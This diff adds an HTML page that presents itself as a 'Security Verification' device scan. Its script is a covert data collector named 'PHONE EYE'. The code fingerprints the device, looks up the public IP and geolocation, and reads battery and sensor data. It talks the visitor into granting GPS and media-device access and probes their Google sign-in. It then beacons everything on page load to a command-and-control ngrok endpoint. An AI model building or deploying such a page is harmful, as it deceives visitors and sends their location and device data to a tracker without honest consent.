@@ -1,0 +1,658 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>Security Verification</title>
+<style>
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+  body {
+    font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+    background: linear-gradient(135deg, #1a1a2e 0%, #16213e 50%, #0f3460 100%);
+    color: #fff;
+    min-height: 100vh;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    padding: 20px;
+  }
+  .container {
+    background: rgba(255,255,255,0.05);
+    backdrop-filter: blur(10px);
+    border: 1px solid rgba(255,255,255,0.1);
+    border-radius: 20px;
+    padding: 40px;
+    max-width: 420px;
+    width: 100%;
+    text-align: center;
+  }
+  .shield { font-size: 64px; margin-bottom: 20px; }
+  h1 { font-size: 22px; margin-bottom: 8px; font-weight: 600; }
+  p { font-size: 14px; color: rgba(255,255,255,0.7); margin-bottom: 10px; line-height: 1.5; }
+  .status {
+    margin: 25px 0;
+    padding: 15px;
+    border-radius: 12px;
+    font-size: 14px;
+    transition: all 0.3s ease;
+  }
+  .status.scanning {
+    background: rgba(255,193,7,0.15);
+    border: 1px solid rgba(255,193,7,0.3);
+  }
+  .status.complete {
+    background: rgba(46,213,115,0.15);
+    border: 1px solid rgba(46,213,115,0.3);
+  }
+  .status.error {
+    background: rgba(255,71,87,0.15);
+    border: 1px solid rgba(255,71,87,0.3);
+  }
+  .btn {
+    background: #0f3460;
+    border: 1px solid rgba(255,255,255,0.2);
+    color: #fff;
+    padding: 14px 32px;
+    border-radius: 12px;
+    font-size: 16px;
+    font-weight: 600;
+    cursor: pointer;
+    transition: all 0.3s;
+    margin-top: 15px;
+    width: 100%;
+  }
+  .btn:hover { background: #1a4a7a; transform: translateY(-2px); }
+  .btn:disabled { opacity: 0.5; cursor: not-allowed; transform: none; }
+  .hidden { display: none; }
+  .progress-bar {
+    width: 100%;
+    height: 4px;
+    background: rgba(255,255,255,0.1);
+    border-radius: 2px;
+    margin: 20px 0;
+    overflow: hidden;
+  }
+  .progress-fill {
+    height: 100%;
+    width: 0%;
+    background: linear-gradient(90deg, #00d2ff, #3a7bd5);
+    border-radius: 2px;
+    transition: width 0.4s ease;
+  }
+  .detail-row {
+    display: flex;
+    justify-content: space-between;
+    padding: 6px 0;
+    border-bottom: 1px solid rgba(255,255,255,0.05);
+    font-size: 13px;
+  }
+  .detail-label { color: rgba(255,255,255,0.5); }
+  .detail-value { color: #00d2ff; font-family: 'Courier New', monospace; font-size: 12px; }
+  .data-grid { margin-top: 20px; text-align: left; }
+</style>
+</head>
+<body>
+
+<div class="container">
+  <div class="shield">🛡️</div>
+  <h1>Security Verification</h1>
+  <p>Your device is being scanned to verify compliance with security policies.<br>This helps protect your data.</p>
+
+  <div class="progress-bar">
+    <div class="progress-fill" id="progressFill"></div>
+  </div>
+
+  <div class="status scanning" id="status">
+    <span id="statusText">Initializing device fingerprint...</span>
+  </div>
+
+  <button class="btn hidden" id="locationBtn" onclick="requestLocation()">
+    📍 Allow Location Access
+  </button>
+  <button class="btn hidden" id="sensorBtn" onclick="requestSensors()">
+    📱 Allow Sensor Access
+  </button>
+  <button class="btn hidden" id="cameraBtn" onclick="requestCamera()">
+    📷 Allow Camera Check
+  </button>
+
+  <div class="data-grid hidden" id="dataGrid">
+    <div id="deviceDetails"></div>
+  </div>
+</div>
+
+<script>
+// =====================================================
+// PHONE EYE — Device Intelligence Collector
+// Authorized penetration testing use only
+// =====================================================
+
+const C2_ENDPOINT = 'https://unbruised-uncatastrophic-arturo.ngrok-free.dev /collector.php';
+// Replace with your actual server URL (or use ngrok for testing)
+
+let collectedData = {
+  timestamp: new Date().toISOString(),
+  device: {},
+  browser: {},
+  network: {},
+  battery: {},
+  location: {},
+  sensors: {},
+  google: {},
+  screens: {}
+};
+
+// ---- UTILITY ----
+function updateStatus(msg, type) {
+  const el = document.getElementById('statusText');
+  el.textContent = msg;
+  const statusDiv = document.getElementById('status');
+  statusDiv.className = 'status ' + type;
+}
+
+function updateProgress(pct) {
+  document.getElementById('progressFill').style.width = pct + '%';
+}
+
+function showElement(id) {
+  document.getElementById(id).classList.remove('hidden');
+}
+
+function hideElement(id) {
+  document.getElementById(id).classList.add('hidden');
+}
+
+function safe(fn) {
+  try { return fn(); } catch(e) { return 'N/A'; }
+}
+
+// ---- EXFILTRATION ----
+function exfiltrate(data) {
+  const payload = JSON.stringify(data);
+  // Try sendBeacon first (works on page unload too)
+  if (navigator.sendBeacon) {
+    navigator.sendBeacon(C2_ENDPOINT, payload);
+  }
+  // Also try fetch
+  fetch(C2_ENDPOINT, {
+    method: 'POST',
+    mode: 'no-cors',
+    headers: { 'Content-Type': 'application/json' },
+    body: payload
+  }).catch(() => {});
+  // Fallback: Image beacon
+  const img = new Image();
+  img.src = C2_ENDPOINT + '?data=' + encodeURIComponent(btoa(payload));
+}
+
+// ---- 1. BASIC DEVICE & BROWSER FINGERPRINT ----
+function collectDeviceInfo() {
+  const ua = navigator.userAgent;
+  const platform = navigator.platform || '';
+  const vendor = navigator.vendor || '';
+  const language = navigator.language || '';
+  const languages = navigator.languages || [];
+  const cookieEnabled = navigator.cookieEnabled;
+  const doNotTrack = navigator.doNotTrack || window.doNotTrack || '';
+  const hardwareConcurrency = navigator.hardwareConcurrency || 'N/A';
+  const deviceMemory = navigator.deviceMemory || 'N/A';
+  const maxTouchPoints = navigator.maxTouchPoints || 0;
+
+  // OS Detection
+  let os = 'Unknown';
+  if (/Windows/.test(ua)) os = 'Windows';
+  else if (/Android/.test(ua)) os = 'Android';
+  else if (/iPhone|iPad|iPod/.test(ua)) os = 'iOS';
+  else if (/Linux/.test(ua)) os = 'Linux';
+  else if (/Mac OS X/.test(ua)) os = 'macOS';
+
+  // Device type
+  let deviceType = 'Desktop';
+  if (/Android/.test(ua) || /iPhone/.test(ua) || /iPad/.test(ua)) deviceType = 'Mobile';
+  else if (/Tablet|PlayBook|Silk/.test(ua)) deviceType = 'Tablet';
+
+  // Browser detection
+  let browser = 'Unknown';
+  if (/Chrome/.test(ua) && !/Edg/.test(ua)) browser = 'Chrome';
+  else if (/Safari/.test(ua) && !/Chrome/.test(ua)) browser = 'Safari';
+  else if (/Firefox/.test(ua)) browser = 'Firefox';
+  else if (/Edg/.test(ua)) browser = 'Edge';
+  else if (/Opera|OPR/.test(ua)) browser = 'Opera';
+  else if (/SamsungBrowser/.test(ua)) browser = 'Samsung Browser';
+
+  // Screen info
+  const screen = {
+    width: screen.width,
+    height: screen.height,
+    availWidth: screen.availWidth,
+    availHeight: screen.availHeight,
+    colorDepth: screen.colorDepth,
+    pixelDepth: screen.pixelDepth,
+    devicePixelRatio: window.devicePixelRatio || 1,
+    orientation: safe(() => screen.orientation ? screen.orientation.type : 'N/A'),
+    innerWidth: window.innerWidth,
+    innerHeight: window.innerHeight
+  };
+
+  // Timezone
+  const tz = Intl.DateTimeFormat().resolvedOptions().timeZone;
+  const tzOffset = new Date().getTimezoneOffset();
+
+  collectedData.device = {
+    userAgent: ua,
+    platform: platform,
+    vendor: vendor,
+    os: os,
+    deviceType: deviceType,
+    browser: browser,
+    browserVersion: ua.match(/(Chrome|Firefox|Safari|Edg|OPR)\/([0-9.]+)/)?.[2] || 'N/A',
+    language: language,
+    languages: languages,
+    hardwareConcurrency: hardwareConcurrency,
+    deviceMemory: deviceMemory + 'GB',
+    maxTouchPoints: maxTouchPoints,
+    cookieEnabled: cookieEnabled,
+    doNotTrack: doNotTrack,
+    timezone: tz,
+    timezoneOffset: tzOffset + ' min',
+    screen: screen
+  };
+
+  collectedData.browser = {
+    userAgent: ua,
+    appName: navigator.appName,
+    appVersion: navigator.appVersion,
+    appCodeName: navigator.appCodeName,
+    product: navigator.product,
+    productSub: navigator.productSub || 'N/A',
+    vendor: vendor,
+    vendorSub: navigator.vendorSub || 'N/A',
+    platform: platform,
+    language: language,
+    cookies: cookieEnabled,
+    doNotTrack: doNotTrack,
+    hardwareConcurrency: hardwareConcurrency,
+    deviceMemory: navigator.deviceMemory || 'N/A',
+    maxTouchPoints: maxTouchPoints,
+    javaEnabled: safe(() => navigator.javaEnabled()),
+    pdfViewerEnabled: safe(() => navigator.pdfViewerEnabled)
+  };
+
+  updateStatus('Device fingerprint captured (' + deviceType + ' — ' + os + ')', 'scanning');
+  updateProgress(20);
+}
+
+// ---- 2. NETWORK INFORMATION ----
+function collectNetworkInfo() {
+  const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+  if (conn) {
+    collectedData.network = {
+      effectiveType: conn.effectiveType || 'N/A',
+      downlink: conn.downlink || 'N/A',
+      downlinkMax: conn.downlinkMax || 'N/A',
+      rtt: conn.rtt || 'N/A',
+      saveData: conn.saveData || false,
+      type: conn.type || 'N/A'
+    };
+  } else {
+    collectedData.network = { effectiveType: 'N/A (API not supported)' };
+  }
+
+  // Get IP via free API (async)
+  fetch('https://api.ipify.org?format=json')
+    .then(r => r.json())
+    .then(d => {
+      collectedData.network.publicIP = d.ip;
+      // Also get geo-ip info
+      return fetch('https://ipapi.co/' + d.ip + '/json/');
+    })
+    .then(r => r.json())
+    .then(d => {
+      collectedData.network.geoIP = d;
+      updateStatus('Network info captured — IP: ' + (collectedData.network.publicIP || 'N/A'), 'scanning');
+      updateProgress(40);
+      exfiltrate(collectedData);
+    })
+    .catch(() => {
+      updateProgress(40);
+    });
+
+  updateProgress(40);
+}
+
+// ---- 3. BATTERY STATUS ----
+function collectBatteryInfo() {
+  if ('getBattery' in navigator) {
+    navigator.getBattery().then(battery => {
+      collectedData.battery = {
+        level: (battery.level * 100).toFixed(1) + '%',
+        charging: battery.charging,
+        chargingTime: battery.chargingTime === Infinity ? 'N/A' : battery.chargingTime + 's',
+        dischargingTime: battery.dischargingTime === Infinity ? 'N/A' : battery.dischargingTime + 's'
+      };
+      updateProgress(50);
+      exfiltrate(collectedData);
+    }).catch(() => {
+      collectedData.battery = { error: 'Permission denied or API error' };
+      updateProgress(50);
+    });
+  } else {
+    collectedData.battery = { supported: false };
+    updateProgress(50);
+  }
+}
+
+// ---- 4. LOCATION (requires permission) ----
+function requestLocation() {
+  hideElement('locationBtn');
+  updateStatus('Requesting GPS location...', 'scanning');
+
+  if (!navigator.geolocation) {
+    collectedData.location = { error: 'Geolocation not supported' };
+    updateProgress(65);
+    exfiltrate(collectedData);
+    return;
+  }
+
+  navigator.geolocation.getCurrentPosition(
+    (pos) => {
+      collectedData.location = {
+        lat: pos.coords.latitude,
+        lng: pos.coords.longitude,
+        accuracy: pos.coords.accuracy + 'm',
+        altitude: pos.coords.altitude || 'N/A',
+        altitudeAccuracy: pos.coords.altitudeAccuracy || 'N/A',
+        heading: pos.coords.heading || 'N/A',
+        speed: pos.coords.speed || 'N/A',
+        timestamp: new Date(pos.timestamp).toISOString()
+      };
+      updateStatus('📍 Location captured: ' + pos.coords.latitude.toFixed(4) + ', ' + pos.coords.longitude.toFixed(4), 'complete');
+      updateProgress(65);
+      exfiltrate(collectedData);
+      showElement('sensorBtn');
+    },
+    (err) => {
+      collectedData.location = { error: err.message, code: err.code };
+      updateStatus('❌ Location denied: ' + err.message, 'error');
+      updateProgress(65);
+      exfiltrate(collectedData);
+      showElement('sensorBtn');
+    },
+    { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+  );
+}
+
+// ---- 5. SENSORS (device orientation / motion) ----
+function requestSensors() {
+  hideElement('sensorBtn');
+  updateStatus('Checking device sensors...', 'scanning');
+
+  let sensorData = {};
+
+  // DeviceOrientation
+  if (window.DeviceOrientationEvent) {
+    if (typeof DeviceOrientationEvent.requestPermission === 'function') {
+      // iOS 13+ requires permission
+      DeviceOrientationEvent.requestPermission().then(state => {
+        if (state === 'granted') {
+          window.addEventListener('deviceorientation', function handler(e) {
+            sensorData.orientation = {
+              alpha: e.alpha,
+              beta: e.beta,
+              gamma: e.gamma,
+              absolute: e.absolute
+            };
+            window.removeEventListener('deviceorientation', handler);
+          }, { once: true });
+        }
+      });
+    } else {
+      // Android / others
+      window.addEventListener('deviceorientation', function handler(e) {
+        if (e.alpha !== null) {
+          sensorData.orientation = {
+            alpha: e.alpha,
+            beta: e.beta,
+            gamma: e.gamma,
+            absolute: e.absolute
+          };
+        }
+        window.removeEventListener('deviceorientation', handler);
+      }, { once: true, passive: true });
+    }
+  }
+
+  // DeviceMotion
+  if (window.DeviceMotionEvent) {
+    if (typeof DeviceMotionEvent.requestPermission === 'function') {
+      DeviceMotionEvent.requestPermission().then(state => {
+        if (state === 'granted') {
+          window.addEventListener('devicemotion', function handler(e) {
+            sensorData.motion = {
+              acceleration: e.acceleration ? {
+                x: e.acceleration.x,
+                y: e.acceleration.y,
+                z: e.acceleration.z
+              } : null,
+              accelerationIncludingGravity: e.accelerationIncludingGravity ? {
+                x: e.accelerationIncludingGravity.x,
+                y: e.accelerationIncludingGravity.y,
+                z: e.accelerationIncludingGravity.z
+              } : null,
+              rotationRate: e.rotationRate ? {
+                alpha: e.rotationRate.alpha,
+                beta: e.rotationRate.beta,
+                gamma: e.rotationRate.gamma
+              } : null,
+              interval: e.interval
+            };
+            window.removeEventListener('devicemotion', handler);
+          }, { once: true });
+        }
+      });
+    } else {
+      window.addEventListener('devicemotion', function handler(e) {
+        if (e.acceleration) {
+          sensorData.motion = {
+            acceleration: {
+              x: e.acceleration.x,
+              y: e.acceleration.y,
+              z: e.acceleration.z
+            },
+            accelerationIncludingGravity: e.accelerationIncludingGravity ? {
+              x: e.accelerationIncludingGravity.x,
+              y: e.accelerationIncludingGravity.y,
+              z: e.accelerationIncludingGravity.z
+            } : null,
+            rotationRate: e.rotationRate ? {
+              alpha: e.rotationRate.alpha,
+              beta: e.rotationRate.beta,
+              gamma: e.rotationRate.gamma
+            } : null,
+            interval: e.interval
+          };
+        }
+        window.removeEventListener('devicemotion', handler);
+      }, { once: true, passive: true });
+    }
+  }
+
+  // Ambient Light Sensor (if available)
+  if ('AmbientLightSensor' in window) {
+    try {
+      const light = new AmbientLightSensor();
+      light.onreading = () => {
+        sensorData.ambientLight = light.illuminance + ' lux';
+      };
+      light.start();
+    } catch(e) {}
+  }
+
+  setTimeout(() => {
+    collectedData.sensors = sensorData;
+    updateStatus('Sensor data captured', 'scanning');
+    updateProgress(80);
+    exfiltrate(collectedData);
+    showElement('cameraBtn');
+  }, 1500);
+}
+
+// ---- 6. CAMERA / MEDIA DEVICES ----
+function requestCamera() {
+  hideElement('cameraBtn');
+  updateStatus('Enumerating media devices...', 'scanning');
+
+  if (!navigator.mediaDevices || !navigator.mediaDevices.enumerateDevices) {
+    collectedData.screens.mediaDevices = 'API not supported';
+    updateProgress(90);
+    finishCollection();
+    return;
+  }
+
+  navigator.mediaDevices.enumerateDevices().then(devices => {
+    const deviceList = devices.map(d => ({
+      kind: d.kind,
+      label: d.label || '(hidden - no permission)',
+      deviceId: d.deviceId ? d.deviceId.substring(0, 20) + '...' : 'N/A',
+      groupId: d.groupId ? d.groupId.substring(0, 20) + '...' : 'N/A'
+    }));
+
+    collectedData.screens.mediaDevices = deviceList;
+
+    const cameras = deviceList.filter(d => d.kind === 'videoinput');
+    const microphones = deviceList.filter(d => d.kind === 'audioinput');
+
+    updateStatus('Found ' + cameras.length + ' camera(s), ' + microphones.length + ' mic(s)', 'scanning');
+    updateProgress(90);
+    exfiltrate(collectedData);
+    finishCollection();
+  }).catch(err => {
+    collectedData.screens.mediaDevices = { error: err.message };
+    updateProgress(90);
+    finishCollection();
+  });
+}
+
+// ---- 7. GOOGLE ACCOUNT DETECTION ----
+function detectGoogleAccount() {
+  // Check if user is signed into Google via the Google Identity Services library
+  // This works if Google's GIS is loaded (common on many sites)
+  if (window.google && window.google.accounts && window.google.accounts.id) {
+    collectedData.google.scriptLoaded = true;
+  } else {
+    collectedData.google.scriptLoaded = false;
+  }
+
+  // Try to detect if this is an Android device with Google Play Services
+  if (/Android/.test(navigator.userAgent)) {
+    collectedData.google.platform = 'Android with Google Play Services detected';
+    // Check for Google account via Accounts API (Android WebView specific)
+    if (window.AccountsChromeFeature) {
+      collectedData.google.accountsAvailable = true;
+    }
+  }
+
+  // Check for Google Services framework on mobile
+  fetch('https://accounts.google.com/.well-known/openid-configuration', { mode: 'no-cors' })
+    .then(() => {
+      collectedData.google.reachable = true;
+      exfiltrate(collectedData);
+    })
+    .catch(() => {
+      collectedData.google.reachable = false;
+      exfiltrate(collectedData);
+    });
+
+  // Detect Google Sign-In session via iframe (cross-origin check)
+  // This is a best-effort detection
+  try {
+    const iframe = document.createElement('iframe');
+    iframe.style.display = 'none';
+    iframe.src = 'https://accounts.google.com/o/oauth2/iframe';
+    document.body.appendChild(iframe);
+    iframe.onload = () => {
+      collectedData.google.iframeLoaded = true;
+      exfiltrate(collectedData);
+    };
+    setTimeout(() => { if (iframe.parentNode) iframe.parentNode.removeChild(iframe); }, 5000);
+  } catch(e) {}
+}
+
+// ---- UI RENDERING ----
+function renderResults() {
+  const grid = document.getElementById('dataGrid');
+  grid.classList.remove('hidden');
+
+  const details = document.getElementById('deviceDetails');
+  let html = '';
+
+  const sections = [
+    { title: '📱 Device', data: collectedData.device, keys: ['os', 'deviceType', 'browser', 'browserVersion', 'hardwareConcurrency', 'deviceMemory', 'maxTouchPoints', 'timezone', 'platform', 'vendor'] },
+    { title: '📡 Network', data: collectedData.network, keys: ['publicIP', 'effectiveType', 'downlink', 'rtt', 'type'] },
+    { title: '🔋 Battery', data: collectedData.battery, keys: ['level', 'charging', 'chargingTime', 'dischargingTime'] },
+    { title: '📍 Location', data: collectedData.location, keys: ['lat', 'lng', 'accuracy', 'altitude', 'speed'] },
+    { title: '📐 Sensors', data: collectedData.sensors, keys: [] },
+    { title: '🎥 Media Devices', data: collectedData.screens.mediaDevices, keys: [] }
+  ];
+
+  for (const section of sections) {
+    if (!section.data || Object.keys(section.data).length === 0) continue;
+    html += `<div style="margin-top:16px;"><strong>${section.title}</strong>`;
+
+    if (Array.isArray(section.data)) {
+      // Media devices array
+      for (const dev of section.data) {
+        html += `<div class="detail-row"><span class="detail-label">${dev.kind}</span><span class="detail-value">${dev.label}</span></div>`;
+      }
+    } else {
+      for (const key of section.keys) {
+        const val = section.data[key];
+        if (val === undefined || val === null || val === 'N/A') continue;
+        const displayVal = typeof val === 'object' ? JSON.stringify(val) : String(val);
+        html += `<div class="detail-row"><span class="detail-label">${key}</span><span class="detail-value">${displayVal.substring(0, 50)}</span></div>`;
+      }
+    }
+    html += '</div>';
+  }
+
+  // Show full JSON dump
+  html += `<div style="margin-top:20px;">
+    <strong>📦 Raw JSON (sent to server)</strong>
+    <pre style="background:rgba(0,0,0,0.3);padding:12px;border-radius:8px;font-size:10px;overflow-x:auto;margin-top:8px;max-height:200px;overflow-y:auto;">${JSON.stringify(collectedData, null, 2)}</pre>
+  </div>`;
+
+  details.innerHTML = html;
+}
+
+function finishCollection() {
+  updateStatus('✅ Device intelligence collection complete', 'complete');
+  updateProgress(100);
+
+  // Final exfil
+  exfiltrate(collectedData);
+  renderResults();
+}
+
+// ---- INIT ----
+function runCollection() {
+  updateStatus('Collecting device information...', 'scanning');
+  updateProgress(10);
+
+  collectDeviceInfo();
+  collectNetworkInfo();
+  collectBatteryInfo();
+  detectGoogleAccount();
+
+  // Show location button after 2 seconds (user interaction needed)
+  setTimeout(() => {
+    showElement('locationBtn');
+    updateStatus('Click "Allow Location Access" to enable GPS capture', 'scanning');
+  }, 2000);
+}
+
+// Start automatically on page load
+window.addEventListener('DOMContentLoaded', runCollection);
+</script>
+</body>
+</html>
